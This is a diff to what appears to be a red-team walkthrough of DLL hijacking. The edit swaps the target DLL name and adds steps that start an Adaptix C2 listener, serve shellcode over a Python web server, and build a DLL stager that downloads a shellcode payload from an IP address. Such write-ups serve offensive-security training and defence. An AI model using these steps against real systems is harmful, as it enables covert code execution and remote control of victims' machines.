@@ -208,9 +208,20 @@ I can also get AI to pull the list for me:
 
 ![](Pasted%20image%2020261231180956.png)
 
-I will target `BCrypt.dll` since this is also not a known DLL so it wont load the legit one from the cache
+I will target `DWord.d` since this is also not a known DLL so it wont load the legit one from the cache
 
 So to do this ill spin up Adaptix C2 and get a listener started, then ill generate some shellcode
 
+```python
+❯❯❯ python3 -m http.server 80   
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+```
 
+Ill start the web server
+
+```python
+❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t dll -o DWord.dll
+```
+
+Then ill use my custom loader script to generate a stager in the format of a DLL
 
